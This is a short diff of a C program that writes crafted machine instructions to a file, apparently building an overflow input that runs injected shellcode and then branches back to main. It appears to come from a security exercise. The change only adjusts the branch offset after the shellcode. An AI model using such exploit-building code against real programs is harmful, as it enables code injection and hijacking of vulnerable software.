@@ -37,7 +37,7 @@ int main(void) {
     fwrite(&uiData, sizeof(unsigned int), 1, psFile);
 
     /* 4. b 0x40089c (<main+64>) */
-    pc_addr = shellcode_addr + 3U * sizeof(unsigned int);
+    pc_addr = shellcode_addr + 4U * sizeof(unsigned int);
     uiData = MiniAssembler_b(0x40089cUL, pc_addr);
     fwrite(&uiData, sizeof(unsigned int), 1, psFile);
 
